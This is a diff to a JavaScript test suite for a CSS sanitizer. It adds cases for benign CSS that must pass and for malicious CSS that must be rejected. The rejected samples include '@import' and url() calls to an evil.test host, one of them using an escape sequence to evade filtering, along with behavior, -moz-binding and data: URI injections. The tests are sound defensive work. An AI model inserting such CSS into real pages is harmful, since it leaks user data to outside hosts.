@@ -734,7 +734,21 @@ describe('#408: diff invariants, PNG bounds, perf budgets, smartFilter aliases/b
 describe('#409: CSS sanitizer, PR comment authorship & escaping, console ANSI stripping, HTML/JSON safety', () => {
   it('blocks malicious and hiding CSS patches while accepting safe layout fixes', () => {
     expect(validateCssPatch('.card { overflow: hidden; padding: 8px; }').safe).toBe(true);
+    // The forbidden words are normal inside longer names and in class names.
+    for (const fine of [
+      '.a { overscroll-behavior: none; }',
+      'html { scroll-behavior: auto; transition-behavior: normal; }',
+      '.data:hover { color: red; }',
+      '.behavior:focus { color: red; }',
+    ]) {
+      expect(validateCssPatch(fine), fine).toEqual({ safe: true });
+    }
     for (const bad of [
+      '.a { behavior: none; }',
+      '.a { BEHAVIOR : none; }',
+      '.a { -moz-binding: none; }',
+      '.a { background: data:text/css,x; }',
+      '.a { .b { color: red } background: data:text/css,x }',
       '@import "https://evil.test/x.css";',
       '.a { background: url(https://evil.test/leak); }',
       '.a { background: \\75 rl(https://evil.test/leak); }',
